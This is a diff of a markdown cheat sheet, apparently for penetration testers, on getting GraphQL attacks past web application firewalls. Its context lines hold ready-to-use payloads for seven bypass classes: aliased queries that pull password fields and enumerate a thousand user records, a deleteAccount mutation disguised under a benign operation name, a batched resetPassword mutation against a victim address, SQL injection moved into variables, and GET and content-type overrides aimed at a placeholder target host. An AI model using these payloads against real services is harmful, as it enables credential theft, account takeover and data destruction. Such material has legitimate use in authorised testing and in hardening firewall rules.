@@ -5,6 +5,7 @@
 Most WAFs inspect GraphQL as text, not parsed AST — substring/regex rules on keywords. Structural primitives let payload appear in traffic without matching rules.
 
 Seven bypass classes:
+
 1. **Alias spamming** — dilute signatures; amplify enumeration
 2. **Operation name tampering** — rename operation (decorative to backend)
 3. **Batched / multi-operation queries** — benign op first, malicious second
@@ -16,11 +17,13 @@ Seven bypass classes:
 ## Variant 1: Alias Spamming
 
 Blocked:
+
 ```graphql
 query { user(id: 1) { password } }
 ```
 
 Bypass — dilute `password` with unrelated fields:
+
 ```graphql
 query getProfile {
   a1: user(id: 1) { p1: password }
@@ -30,11 +33,13 @@ query getProfile {
 ```
 
 Bonus: alias mechanism enables mass enumeration in one request (rate-limiting bypass):
+
 ```graphql
 query { a1: user(id:1){name} a2: user(id:2){name} a3: user(id:3){name} ...a1000: user(id:1000){name} }
 ```
 
 Through Caido:
+
 ```http
 POST /graphql HTTP/2
 Host: api.target.example.com
@@ -46,11 +51,13 @@ Content-Type: application/json
 ## Variant 2: Operation Name Tampering
 
 Blocked:
+
 ```graphql
 mutation deleteAccount($id: ID!) { deleteAccount(id: $id) { success } }
 ```
 
 Bypass — rename operation to benign string (operation name is decorative; field call is what executes):
+
 ```graphql
 mutation FetchUserProfile($id: ID!) { deleteAccount(id: $id) { success } }
 ```
@@ -65,10 +72,12 @@ mutation FetchUserProfile($id: ID!) { deleteAccount(id: $id) { success } }
 ```
 
 Or mixed in one query body, selecting operation via `operationName`:
+
 ```graphql
 query Health { health }
 mutation Reset { resetPassword(email:"victim@x"){success} }
 ```
+
 ```json
 {"query":"<above>","operationName":"Reset"}
 ```
@@ -86,11 +95,13 @@ Detect: `extensions.persistedQuery` in app traffic.
 ## Variant 5: Variable Substitution
 
 Blocked (literal in query):
+
 ```graphql
 query { user(email: "victim@target' OR '1'='1") { id } }
 ```
 
 Bypass — move SQLi to `variables`:
+
 ```json
 {"query":"query GetUser($e: String!) { user(email: $e) { id } }",
  "variables":{"e":"victim@target' OR '1'='1"}}
@@ -113,11 +124,13 @@ fragment AuthBits on User { password }
 ## Variant 7: Method / Content-Type Override
 
 GET with URL-encoded query (WAF may only inspect POST bodies):
+
 ```http
 GET /graphql?query=%7B+user(id%3A1)%7Bemail+password%7D+%7D HTTP/2
 ```
 
 `application/graphql` content type strips JSON wrapper — some WAFs don't inspect non-JSON:
+
 ```http
 POST /graphql HTTP/2
 Content-Type: application/graphql
